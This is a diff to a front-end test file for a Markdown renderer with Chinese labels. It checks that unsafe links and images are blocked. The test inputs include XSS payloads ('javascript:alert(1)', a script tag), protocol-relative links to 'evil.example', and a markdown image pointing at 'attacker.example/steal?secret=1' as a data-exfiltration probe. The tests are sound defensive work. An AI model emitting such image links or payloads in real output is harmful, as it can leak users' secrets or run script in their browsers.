@@ -34,6 +34,8 @@ describe('MarkdownView 安全 GFM 渲染', () => {
     expect(isSafeMarkdownUrl('mailto:dev@example.com')).toBe(true)
     expect(isSafeMarkdownUrl('javascript:alert(1)')).toBe(false)
     expect(isSafeMarkdownUrl('data:text/html,<script>alert(1)</script>')).toBe(false)
+    expect(isSafeMarkdownUrl('/api/board')).toBe(false)
+    expect(isSafeMarkdownUrl('//evil.example/phish')).toBe(false)
 
     const md = [
       '### 进度汇总',
@@ -44,7 +46,9 @@ describe('MarkdownView 安全 GFM 渲染', () => {
       '| --- | --- |',
       '| KB-001 | ~~旧状态~~ **待审查** |',
       '',
-      '[安全链接](https://example.com) 与 [危险链接](javascript:alert(1))',
+      '[安全链接](https://example.com) 与 [危险链接](javascript:alert(1)) 与 [相对路径](/api/restart) 与 [协议相对](//evil.example)',
+      '',
+      '![外泄探针](https://attacker.example/steal?secret=1)',
       '',
       '<script>window.__xss = true</script>',
       '',
@@ -59,11 +63,15 @@ describe('MarkdownView 安全 GFM 渲染', () => {
     expect(container.querySelector('table.supervisor-md-table')).toBeTruthy()
     expect(container.querySelector('del')?.textContent).toBe('旧状态')
     expect(container.querySelector('script')).toBeNull()
+    expect(container.querySelector('img')).toBeNull()
+    expect(screen.getByText('[图片：外泄探针]')).toBeTruthy()
 
     const safeLink = screen.getByRole('link', { name: '安全链接' })
     expect(safeLink.getAttribute('href')).toBe('https://example.com')
     expect(safeLink.getAttribute('rel')).toBe('noopener noreferrer')
     expect(screen.queryByRole('link', { name: '危险链接' })).toBeNull()
+    expect(screen.queryByRole('link', { name: '相对路径' })).toBeNull()
+    expect(screen.queryByRole('link', { name: '协议相对' })).toBeNull()
     expect(screen.getByText('危险链接')).toBeTruthy()
     expect(container.querySelector('.supervisor-code-lang')?.textContent).toBe('ts')
   })
